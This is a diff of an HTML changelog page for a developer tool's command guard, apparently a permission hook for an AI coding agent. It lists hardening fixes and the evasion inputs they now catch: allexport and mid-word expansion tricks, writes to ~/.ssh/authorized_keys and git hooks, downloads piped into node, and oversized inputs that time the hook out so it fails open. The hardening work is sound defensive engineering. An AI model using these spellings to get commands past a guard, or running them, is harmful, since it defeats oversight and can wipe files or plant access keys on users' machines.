@@ -18,7 +18,7 @@
 <meta property="og:image:height" content="630">
 <meta property="og:image:alt" content="developer-os documentation">
 <meta name="twitter:card" content="summary_large_image">
-<meta name="dos-source" content="CHANGELOG.md@955c2f17870c">
+<meta name="dos-source" content="CHANGELOG.md@8d213f047e4f">
 <link rel="preload" as="font" type="font/woff2" href="../assets/fonts/ibm-plex-sans-latin-wght.woff2" crossorigin>
 <link rel="stylesheet" href="../assets/site.css">
 </head>
@@ -153,6 +153,60 @@ the pin from <code>scripts/claude-code/package.json</code> and fails a workflow 
 </ul>
     <h3 id="unreleased-fixed">Fixed</h3>
 <ul>
+<li>Guard, GUARD-19: every short-option cluster test is linear, so a 100 KB word such as <code>sh -ccc…c1</code> or
+<code>git commit -nnn…n1</code> is read in well under a second instead of running past the 10 s hook timeout, which fails open.</li>
+<li>Guard: a chain of command positions (<code>eval eval … x</code>) is scanned in linear time, since the install, infra, publish
+and test-file checks read the command name before the words after it, and a line of many empty segments (<code>;;;…</code>)
+skips each one; the GUARD-14 symlink-farm test builds a line long enough on Linux's short temp path too.</li>
+<li>Guard, GUARD-20: zsh's allexport spellings <code>zsh --all-export</code> (a long option name read without case, <code>-</code> or <code>_</code>),
+<code>emulate sh -o allexport</code> and <code>setopt -m 'allex*'</code> (patterns) turn allexport on, so a later program variable asks.</li>
+<li>Guard, GUARD-12 and GUARD-16: a program variable whose value is a command substitution or a variable
+(<code>GIT_SSH_COMMAND=$(cat f) git fetch</code>) asks instead of reading as empty, and <code>--upload-pack</code>, <code>--receive-pack</code>,
+<code>--exec</code> and <code>clone -u</code> ask like a program key; a program config key asks with any value, an inert one included
+(<code>git -c core.pager=cat log</code>, <code>git config pager.log false</code>), and a bare word <code>HOME</code> is no longer read as the home
+directory (on a line with no <code>$</code> or backquote).</li>
+<li>Guard, GUARD-13: allexport is read by its polarity, so <code>set +o noallexport</code>, <code>setopt +o noallexport</code>, <code>unsetopt +a</code>,
+<code>unsetopt +o allexport</code>, <code>zsh +o noallexport -c …</code>, <code>SHELLOPTS=allexport bash -c …</code> and <code>export SHELLOPTS=allexport</code>
+ask like <code>set -a</code>. <code>readonly -x GIT_SSH_COMMAND=…</code>,
+<code>export $V=…</code> with <code>V=GIT_SSH_COMMAND</code>, <code>export ${A}_COMMAND=…</code> with <code>A=GIT_SSH</code> and <code>set -a; printf -v $N …</code> with
+<code>N=GIT_SSH_COMMAND</code> ask too. A <code>${NAME:=v}</code> in the middle of a word (<code>r${GIT_ASKPASS:=m} -rf ~</code>,
+<code>git pu${VISUAL:=sh} -f origin x</code>) and zsh's <code>${GIT_PAGER::=rm} -rf ~</code> read as the value they assign. A directory of the stack named in an operand (<code>cd ~/.ssh; cd /tmp; cp x ~1/authorized_keys</code>)
+is read in each directory entered so far, as it already was in a redirect. The directory stack keeps its newest
+entries (<code>cd -</code> and <code>~-/f</code> after 8 or 17 <code>cd</code>s read the directory just left, not the oldest ones), a <code>/$HOME/.ssh</code>
+path counts as a home path, and any dropped candidate, a protected one too
+(<code>cd /w/p/.git/hooks; cd /n1; …; cd /n4; echo k &gt;&gt; pre-commit</code>), makes a relative write ask. <code>-a</code> in a shell's
+options is read wherever it stands among the words after the shell name (<code>bash script.sh -a</code> asks). No <code>set +a</code>,
+<code>setopt noallexport</code> or <code>unsetopt allexport</code> ends allexport (a name assigned under <code>set -a</code> stays exported, and the
+shell may be bash).</li>
+<li>Guard, review round 1 of the GUARD batch: the program-variable scan is linear (<code>X=</code> plus <code>editor.</code> 12000 times took 11 s
+and let the hook time out); a program config key asks with any value (<code>git config core.pager 'cat;/tmp/p'</code>,
+<code>git -c 'core.pager=cat -; sh x' log</code>); any dropped directory makes a relative write ask;
+<code>zsh --emulate sh -a -c '…'</code> asks;
+parallel-lanes integrate no longer refuses a commit that adds or bumps a submodule gitlink. The second part of the
+round: a word holding any number of mid-word <code>${NAME:=v}</code> markers is read in one linear pass (it stopped at 8); a program
+variable or a <code>git config</code> value that holds <code>$</code> or a backquote after an empty quote pair
+(<code>GIT_SSH_COMMAND=""$(cat f) git fetch</code>, <code>git config core.pager $(cat f)</code>) asks; <code>--u=</code>, <code>--e=</code> and any <code>--</code> plus one
+letter of <code>--upload-pack</code>, <code>--receive-pack</code> and <code>--exec</code> ask; <code>~+</code> is read as a stack word (<code>cd ~/.ssh; echo k &gt;&gt; ~+/authorized_keys</code>);
+and <code>curl u | node -e 0 --title x -i</code> asks (the word after a long option may be its value).</li>
+<li>Guard, review round 2 of the GUARD batch: a program variable's inert value (<code>cat</code>, <code>true</code>, <code>/dev/null</code> …) is the whole
+value, so <code>GIT_PAGER='cat;/tmp/p' git log</code> and <code>GIT_PAGER=cat\ /tmp/p git log</code> ask while
+<code>GIT_PAGER=cat git log --format='%an &lt;%ae&gt;'</code> passes; a tab or a newline before <code>$(…)</code> in a <code>git config</code> value asks.
+<code>bash --norc|--posix|--login|--noprofile -a -c …</code>, <code>zsh --no-rcs -a -c …</code>, <code>bash 2&gt;/dev/null -a -c …</code>,
+<code>bash &lt;&gt; f -a -c …</code>, <code>zsh &gt;! f -a -c …</code>, <code>bash $Z -a -c …</code> and <code>bash $TMPDIR -a -c …</code> ask: no word ends a shell's options.
+<code>set -a; GIT_SSH_COMMAND=cat; set +a; GIT_SSH_COMMAND=/tmp/p; git fetch</code> asks (a changed contract: <code>set -a; set +a;
+GIT_SSH_COMMAND=x; git fetch</code> passed, no reset is read now). After an eviction every relative write asks, a <code>..</code> write
+under the home directory (<code>cd ~/Documents; cd ~/Desktop; cd ~/x/n1; …; curl -o../.zshrc https://x/y</code>) and a write after
+a directory the line spells with a quote, a backslash or a <code>$</code> included. <code>held_names</code> reads each word once and stops at a work cap (a past-the-cap word reads as naming a
+program variable) and the words after a repeated <code>eval</code>, <code>export</code> or <code>printf</code> are read once per segment (1100 <code>eval</code>s took
+2 s), an option cluster before a program variable is read without the 200-character cap (<code>print -</code> plus 199 <code>r</code> and
+<code>vGIT_SSH_COMMAND</code> asks), the <code>-rf</code> cluster matches that took a quadratic regex (<code>-</code> plus 100000 <code>r</code>: 27 s) are linear, and <code>curl u | node</code> -e 0 --no-warnings -i</code> asks (a flag that takes no value does not hide <code>-i</code>).</li>
+<li>parallel-lanes, GUARD-13: integrate reads every file a lane commit changes for a token pattern, not only binary files and
+the extensions a path-based scanner skips, so a secret in <code>package-lock.json</code>, <code>m.bin</code> or <code>s.gltf</code> is refused before the
+hook runs; a commit that changes more than 1000 files is refused.</li>
+<li>Guard, GUARD-14: resolving the written paths on disk has a deadline (7 s from the start of the scan) and a cap of 32
+symbolic links per path, past which the line asks <code>slow-written</code> (a crafted symlink farm took 17.9 s and let the hook time
+out). <code>print -</code> followed by 70 <code>r</code> and <code>vGIT_SSH_COMMAND</code> asks (the whole word before a program variable is tested, not a
+64-character window), and <code>setopt -1a</code> / <code>unsetopt -1a</code> count as allexport (zsh option letters include digits).</li>
 <li>Guard, review round 4: <code>operand_targets</code> stays linear when a line has many <code>cd</code>s and hundreds of <code>-exec cp a b +</code>
 (a crafted 6 KB line took 7.6 s of CPU and could outlast the hook timeout); past 5 s, reading the written paths and
 their <code>cd</code> walk stops and asks <code>slow-written</code>. A <code>cd</code> after a keyword, <code>time</code> or an assignment (<code>if cd ~/.ssh; then …</code>, <code>X=1 cd ~/.ssh</code>)
@@ -166,6 +220,8 @@ let an earlier protected write through) and reads POSIX classes (<code>~/.[[:alp
 (<code>~/.s(s)h</code>). A <code>CDPATH</code> is read up to 8 directories (a 2100-entry one made the <code>cd</code> walk quadratic); a zsh
 <code>cdpath</code> array, subscript, <code>set -A</code> or <code>read</code> counts as <code>~/.ssh</code>. <code>git config -zt path core.fsmonitor x</code> and
 <code>curl u | python3 -i x.py</code> ask.</li>
+<li>Guard, GUARD-15: a download piped into <code>node -i -e 0</code>, <code>node -ie 0</code>, <code>node --interactive -e 0</code> or <code>node -p 1 -i</code> asks
+(node's <code>-i</code> enters the REPL on stdin after <code>-e</code>/<code>-p</code> code); <code>node -e 0</code> and <code>node x.js -i</code> still pass.</li>
 <li>audit workflow: the Check screen refuses a backslash, <code>$'</code> or <code>$&quot;</code> outside quotes, so an escaped quote or an ANSI-C
 string cannot hide a second command
 (D40 amended 2026-12-16), and a workflow audit of <code>.</code> says how many reviewers it starts and asks first.</li>
